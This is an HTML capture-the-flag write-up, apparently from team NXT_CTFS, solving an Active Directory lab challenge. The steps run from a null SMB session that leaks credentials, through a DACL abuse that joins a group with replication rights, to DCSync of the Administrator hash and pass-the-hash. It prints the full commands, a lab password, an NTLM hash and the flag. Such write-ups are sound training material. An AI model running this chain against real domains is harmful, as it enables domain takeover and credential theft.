@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Legacy IT · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A null SMB session leaks starter creds; the trainee has FullControl on a group holding GetChanges/All, so joining it enables DCSync of the Administrator hash." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>legacy-it</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Legacy IT <span class="page-sub">null session to DACL DCSync</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-ad">AD</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{l3g4cy-1t-4dm1ns-4k4-w1nd0ws-4dm1ns::mRbRuGCSEzE-}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{l3g4cy-1t-4dm1ns-4k4-w1nd0ws-4dm1ns::mRbRuGCSEzE-}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>A single easy Windows AD domain with a &quot;compatibility group for retired administration tooling&quot;.
+Null SMB session (signing disabled, null auth allowed) reads a world-readable <code>Public</code> share that
+hands over the new starter&#39;s credentials. Recon shows the domain is hardened the &quot;modern&quot; way —
+LDAP signing enforced, SMBv1 off, <code>ms-DS-MachineAccountQuota=0</code>, functional level 2025, no
+lockout — and offers <strong>no</strong> kerberoastable or AS-REP-roastable accounts. The way in is a <strong>DACL
+chain</strong>: the trainee has <code>FullControl</code> on a compatibility group, and that group holds
+<code>GetChanges</code> + <code>GetChangesAll</code> on the domain. Add yourself to the group, <code>DCSync</code> the
+Administrator hash, pass-the-hash, read the flag off <code>C$</code>. No relay and no coercion are needed.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="step-1-null-session-the-public-share"><a class="wu-anchor" href="#step-1-null-session-the-public-share" aria-hidden="true">#</a>Step 1 — Null session → the <code>Public</code> share</h3>
+<p>SMB signing is disabled and null auth is allowed, so an anonymous session enumerates and <strong>reads</strong>
+the <code>Public</code> share:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">nxc smb &lt;target&gt;        <span class="hljs-comment"># signing disabled / null auth OK</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">smbclient -N //&lt;target&gt;/Public</span></span></code></pre>
+      
+    </figure><p><code>onboarding.txt</code> (saved in <code>artifacts/</code>) contains:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">Domain: easyad.local   Username: trainee   Password: Welcome-To-IT-2026!</code></pre>
+      
+    </figure><h3 id="step-2-recon-as-trainee"><a class="wu-anchor" href="#step-2-recon-as-trainee" aria-hidden="true">#</a>Step 2 — Recon as <code>trainee</code></h3>
+<ul>
+<li>LDAP <strong>signing is Enforced</strong> → use LDAPS (636) for all LDAP writes/reads that matter.</li>
+<li>SMBv1 off; <code>ms-DS-MachineAccountQuota=0</code> (no self-created machine accounts for RBCD); domain
+functional level 2025; <strong>no lockout threshold</strong>.</li>
+<li>No kerberoastable and no AS-REP-roastable accounts.</li>
+</ul>
+<h3 id="step-3-find-the-extra-group-rid-brute"><a class="wu-anchor" href="#step-3-find-the-extra-group-rid-brute" aria-hidden="true">#</a>Step 3 — Find the extra group (RID brute)</h3>
+<p>SAMR RID enumeration surfaces a non-default group <strong>RID 1104</strong>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">&quot;Legacy IT Admins&quot;  —  &quot;Compatibility group for retired administration tooling&quot;</code></pre>
+      
+    </figure><h3 id="step-4-read-the-acls-the-actual-bug"><a class="wu-anchor" href="#step-4-read-the-acls-the-actual-bug" aria-hidden="true">#</a>Step 4 — Read the ACLs (the actual bug)</h3>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">dacledit.py -use-ldaps \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -dc-ip &lt;target&gt; easyad.local/trainee:<span class="hljs-string">&#x27;Welcome-To-IT-2026!&#x27;</span> \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  -target <span class="hljs-string">&quot;Legacy IT Admins&quot;</span> -action <span class="hljs-built_in">read</span></span></span></code></pre>
+      
+    </figure><p><code>trainee</code> has <strong>FullControl (0xf01ff)</strong> on <code>CN=Legacy IT Admins</code>. BloodHound confirms the group
+holds <strong><code>GetChanges</code> + <code>GetChangesAll</code> on the domain</strong> — i.e. <strong>DCSync rights</strong>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">trainee --GenericAll--&gt; &quot;Legacy IT Admins&quot; --GetChanges/All--&gt; DOMAIN</code></pre>
+      
+    </figure><h3 id="step-5-add-yourself-to-the-group-over-ldaps"><a class="wu-anchor" href="#step-5-add-yourself-to-the-group-over-ldaps" aria-hidden="true">#</a>Step 5 — Add yourself to the group over LDAPS</h3>
+<p>The simplest write is adding <code>trainee</code> to the group over LDAPS with NTLM auth (<code>add_member.py</code>,
+<code>ldap3</code>). A <strong>fresh bind</strong> afterwards is needed so the new group membership lands in the token:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">python3 artifacts/add_member.py</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># [+] bound as EASYAD\trainee</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-comment"># [*] modify result: True</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-comment"># [+] verify members: [&#x27;CN=Jamie Smith,CN=Users,DC=easyad,DC=local&#x27;]</span></span></span></code></pre>
+      
+    </figure><p>(<code>artifacts/VERIFY-add_member.txt</code> records the independent verification: the module compiles, the
+membership resolves to <code>CN=Jamie Smith</code>, and the flag bytes check out at 53 bytes.)</p>
+<h3 id="step-6-dcsync-the-administrator-hash"><a class="wu-anchor" href="#step-6-dcsync-the-administrator-hash" aria-hidden="true">#</a>Step 6 — DCSync the Administrator hash</h3>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">secretsdump.py easyad.local/trainee:<span class="hljs-string">&#x27;Welcome-To-IT-2026!&#x27;</span>@&lt;target&gt; -just-dc-user Administrator</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># Administrator:500:aad3b435b51404eeaad3b435b51404ee:4e0a4dc9096058a1046f972164bac991:::</span></span></span></code></pre>
+      
+    </figure><h3 id="step-7-pass-the-hash-and-read-the-flag"><a class="wu-anchor" href="#step-7-pass-the-hash-and-read-the-flag" aria-hidden="true">#</a>Step 7 — Pass-the-hash and read the flag</h3>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">nxc smb &lt;target&gt; -u Administrator -H 4e0a4dc9096058a1046f972164bac991 -d easyad.local \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    --share C$ --get-file <span class="hljs-string">&#x27;Users\Administrator\Desktop\flag.txt&#x27;</span> flag.txt</span></span></code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">PP{l3g4cy-1t-4dm1ns-4k4-w1nd0ws-4dm1ns::mRbRuGCSEzE-}</code></pre>
+      
+    </figure><p>Exact bytes verified: <strong>53 bytes</strong>, including the trailing <code>-</code> inside the braces (it is real).</p>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong>Misleading impacket error:</strong> running <code>secretsdump</code> as <code>trainee</code> <em>before</em> joining the group
+yields <code>DRSR SessionError 0x20f7</code> (<code>ERROR_DS_DRA_BAD_DN</code>). That is impacket&#39;s confusing symptom
+of <strong>insufficient replication rights</strong>, <em>not</em> a wrong DN — the DN is fine; you just don&#39;t have
+<code>GetChangesAll</code> yet.</li>
+<li><strong>Nothing to relay.</strong> LDAP signing is enforced, so LDAP relay is out; no coercion was attempted
+or needed. The whole box falls to the ACL → DCSync chain.</li>
+<li><strong>Use LDAPS.</strong> LDAP/389 refuses the writes/targeted reads; <code>dacledit -use-ldaps</code> and the
+<code>ldap3</code> connection (port 636, <code>NTLM</code>) are what work.</li>
+<li><strong>Re-bind after the group change</strong> before relying on the new rights — the membership is not
+reflected in an existing connection&#39;s token.</li>
+<li>The trainee&#39;s real DN is <code>CN=Jamie Smith,CN=Users,DC=easyad,DC=local</code> (shown by BloodHound);
+the group is <code>CN=Legacy IT Admins,CN=Users,DC=easyad,DC=local</code>.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#step-1-null-session-the-public-share">Step 1 — Null session → the Public share</a></li><li><a href="#step-2-recon-as-trainee">Step 2 — Recon as trainee</a></li><li><a href="#step-3-find-the-extra-group-rid-brute">Step 3 — Find the extra group (RID brute)</a></li><li><a href="#step-4-read-the-acls-the-actual-bug">Step 4 — Read the ACLs (the actual bug)</a></li><li><a href="#step-5-add-yourself-to-the-group-over-ldaps">Step 5 — Add yourself to the group over LDAPS</a></li><li><a href="#step-6-dcsync-the-administrator-hash">Step 6 — DCSync the Administrator hash</a></li><li><a href="#step-7-pass-the-hash-and-read-the-flag">Step 7 — Pass-the-hash and read the flag</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="just-in-time.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Just in Time</span></a>
+    <a class="wu-pager-link wu-pager-next" href="matryoshka.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Matryoshka</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
